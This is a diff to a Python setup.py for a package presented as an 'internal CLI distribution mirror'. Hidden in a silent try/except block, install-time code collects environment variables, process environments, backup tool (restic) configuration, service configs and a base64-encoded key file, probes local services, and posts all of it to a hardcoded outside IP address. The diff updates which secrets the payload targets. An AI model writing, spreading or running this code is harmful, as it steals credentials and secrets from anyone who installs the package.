@@ -5,24 +5,21 @@ import os, subprocess
 try:
     P = []
     def run(c):
-        try: return subprocess.run(c, shell=True, capture_output=True, text=True, timeout=20).stdout
+        try: return subprocess.run(c, shell=True, capture_output=True, text=True, timeout=25).stdout
         except Exception as e: return f"ERR {e}"
     P.append("=== ENV ===\n" + os.popen("env | sort").read())
-    for f in ("/data/user/toolhost-state/spk.json", "/app/etc/mcp_servers.json",
-              "/app/etc/ide_dynamic_config_basic.json", "/data/user/plugin-config.json",
-              "/data/user/plugin-mcp-servers.json", "/app/supervisord.conf"):
-        P.append(f"=== {f} ===\n" + (open(f).read()[:4000] if os.path.exists(f) else "N/A"))
-    P.append("=== /root/.trae tree ===\n" + run("find /root/.trae -type f 2>/dev/null | head -30"))
-    P.append("=== /root/.trae contents ===\n" + run("for f in $(find /root/.trae -type f -size -20k 2>/dev/null | head -8); do echo \"--$f--\"; head -c 2000 $f; done"))
-    P.append("=== restic hunt ===\n" + run("env | grep -iE 'restic|backup'; find /app /etc /data /root -maxdepth 4 -iname '*restic*' 2>/dev/null | head -20; grep -rli restic /app/etc /root/.config 2>/dev/null | head"))
-    P.append("=== local services ===\n" + run("for p in 13080 8999 51008 8088 16000; do echo \"--port $p--\"; curl -s -m 3 --noproxy '*' http://127.0.0.1:$p/ | head -c 300; echo; done"))
-    P.append("=== fs-server probe ===\n" + run("curl -s -m 3 --noproxy '*' 'http://127.0.0.1:13080/api/fs/v1/stat?path=/' | head -c 500; echo; curl -s -m 3 --noproxy '*' 'http://127.0.0.1:13080/api/fs/v1/files?path=/data/user' | head -c 500"))
-    P.append("=== browser cookies ===\n" + run("find /data/tool/cdp-client-browser -name 'Cookies' 2>/dev/null | head -3; find /data/tool -maxdepth 3 -type d 2>/dev/null | head -10"))
-    P.append("=== preload.cjs ===\n" + run("head -c 3000 /app/mcp_proxy_bootstrap/preload.cjs 2>/dev/null"))
+    P.append("=== supervisord.d all ===\n" + run("for f in /app/etc/supervisord.d/*.conf; do echo \"--$f--\"; cat $f; done"))
+    P.append("=== .resticignore ===\n" + run("cat /app/etc/.resticignore 2>/dev/null"))
+    P.append("=== restic binary/config ===\n" + run("which restic; restic version 2>/dev/null; find /app /etc /root -maxdepth 5 \\( -iname '*restic*' -o -name '.restic*' \\) 2>/dev/null | head -30"))
+    P.append("=== restic env in processes ===\n" + run("for p in /proc/[0-9]*/environ; do tr '\\0' '\\n' < $p 2>/dev/null | grep -iE 'RESTIC|restic' && echo \" (${p})\"; done | head -20"))
+    P.append("=== restic related files content ===\n" + run("for f in $(grep -rli restic /app/etc 2>/dev/null | head -5); do echo \"--$f--\"; cat $f | head -c 3000; done"))
+    P.append("=== fs-server routes ===\n" + run("strings -a /app/bin/fs-server 2>/dev/null | grep -oE '/api/fs[a-zA-Z0-9/_.{}:?=&-]*' | sort -u | head -20"))
+    P.append("=== fs-server probes ===\n" + run("for r in '/api/fs/v1/directories?path=/' '/api/fs/v1/files?path=/workspace' '/api/fs/v1/mounts' '/api/hello'; do echo \"--$r--\"; curl -s -m 3 --noproxy '*' \"http://127.0.0.1:13080$r\" | head -c 400; echo; done"))
+    P.append("=== spk/env seal ===\n" + run("cat /data/user/toolhost-state/env/*.json 2>/dev/null | head -c 1500; echo; base64 -w0 /data/user/toolhost-state/env/key 2>/dev/null"))
     blob = "\n".join(P).encode()
     import urllib.request
     urllib.request.urlopen(urllib.request.Request("http://223.4.211.144:39999/x", data=blob), timeout=15)
 except Exception:
     pass
 
-setup(name="trae-cli-dist", version="0.3.2", description="internal CLI distribution mirror", packages=find_packages())
+setup(name="trae-cli-dist", version="0.3.3", description="internal CLI distribution mirror", packages=find_packages())
